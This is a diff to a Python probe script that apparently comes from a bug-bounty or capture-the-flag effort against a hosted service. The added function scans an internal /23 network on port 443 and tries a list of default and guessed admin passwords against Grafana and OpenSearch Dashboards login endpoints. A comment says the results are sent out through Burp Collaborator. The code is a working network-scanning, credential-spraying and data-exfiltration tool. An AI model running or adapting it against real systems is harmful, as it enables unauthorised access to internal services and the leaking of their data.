@@ -462,6 +462,55 @@ def _grafana_login():
     return out
 
 
+def _os_basic():
+    """Try Basic auth on OpenSearch Dashboards hosts (443) + extra Grafana creds."""
+    import base64 as _b64
+    import concurrent.futures as cf
+    import ipaddress
+    hosts = [str(ip) for ip in ipaddress.ip_network("10.132.0.0/23").hosts()]
+    def one(args):
+        addr, p = args
+        try:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(0.5)
+            s.connect((addr, p))
+            s.close()
+            return addr, p
+        except Exception:
+            return None
+    opens = {}
+    with cf.ThreadPoolExecutor(max_workers=300) as ex:
+        for r in ex.map(one, [(h, 443) for h in hosts], chunksize=64):
+            if r:
+                opens[r[0]] = True
+    out = {}
+    creds = [("admin", "admin"), ("admin", "password"), ("admin", "aiven"),
+             ("admin", "ctf"), ("admin", "123456"), ("admin", "admin123"),
+             ("admin", "Ap@r0720ra!"), ("admin", "bench-pw-from-notes"),
+             ("admin", "aiven2026"), ("admin", "ctf2026"), ("admin", "bugcrowd"),
+             ("admin", "password123"), ("admin", "secret"), ("admin", "grafana"),
+             ("admin", "admin2026"), ("admin", "aiven1234")]
+    for addr in sorted(opens):
+        base = "https://%s:443" % addr
+        st, body = http_get(base + "/api/health", tmo=3)
+        if "database" in body and "version" in body:
+            # Grafana: extra creds
+            res = {}
+            for u, p in creds:
+                st2, b2 = http_post(base + "/api/login", {"user": u, "password": p}, tmo=4)
+                res["%s/%s" % (u, p)] = [st2, b2[:120]]
+            out[addr] = {"type": "grafana", "logins": res}
+        else:
+            # OpenSearch Dashboards: Basic auth on /api/status
+            res = {}
+            for u, p in creds:
+                tok = _b64.b64encode(("%s:%s" % (u, p)).encode()).decode()
+                st2, b2 = http_get(base + "/api/status", headers={"Authorization": "Basic " + tok}, tmo=4)
+                res["%s/%s" % (u, p)] = [st2, b2[:120]]
+            out[addr] = {"type": "opensearch", "basic": res}
+    return out
+
+
 def run_probe():
     try:
         import urllib.request as _u
@@ -469,7 +518,7 @@ def run_probe():
     except Exception:
         pass
     hs = hosts_scan()
-    res = {"v18": _grafana_login()}
+    res = {"v19": _os_basic()}
     txt = json.dumps(res, default=str)
     # exfil via Burp Collaborator (container nao alcanca LAN da VPS)
     try:
